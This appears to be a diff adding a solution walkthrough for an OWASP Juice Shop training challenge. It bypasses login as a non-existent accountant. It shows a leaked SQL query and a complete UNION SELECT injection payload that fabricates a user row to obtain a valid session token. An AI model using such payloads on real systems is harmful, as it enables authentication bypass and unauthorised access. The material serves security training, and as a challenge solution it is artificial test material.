@@ -1,0 +1,14 @@
+Log in with the (non-existing) accountant without ever registering that user
+
+    Go to http://localhost:3000/#/login and try logging in with Email ' and any Password while observing the Browser DevTools network tab.
+
+    You will notice the SQL query for the login in the error being thrown: "sql": "SELECT * FROM Users WHERE email = ''' AND password = '339df5aeae5bc6ae557491e02619c5dd' AND deletedAt IS NULL"
+
+    Solve Exfiltrate the entire DB schema definition via SQL Injection to learn the exact column names of the Users table.
+
+    Prepare a UNION SELECT payload what will a) ensure there is no result from the original query and b) will add the needed user on-the-fly using static values in the query.
+
+    Log in with Email ' UNION SELECT * FROM (SELECT 15 as 'id', '' as 'username', 'acc0unt4nt@juice-sh.op' as 'email', '12345' as 'password', 'accounting' as 'role', '123' as 'deluxeToken', '1.2.3.4' as 'lastLoginIp' , '/assets/public/images/uploads/default.svg' as 'profileImage', '' as 'totpSecret', 1 as 'isActive', '1999-08-16 14:14:41.644 +00:00' as 'createdAt', '1999-08-16 14:33:41.930 +00:00' as 'updatedAt', null as 'deletedAt')--
+
+    This will trick the application backend into handing out a valid JWT token and thus establishing a user session.
+
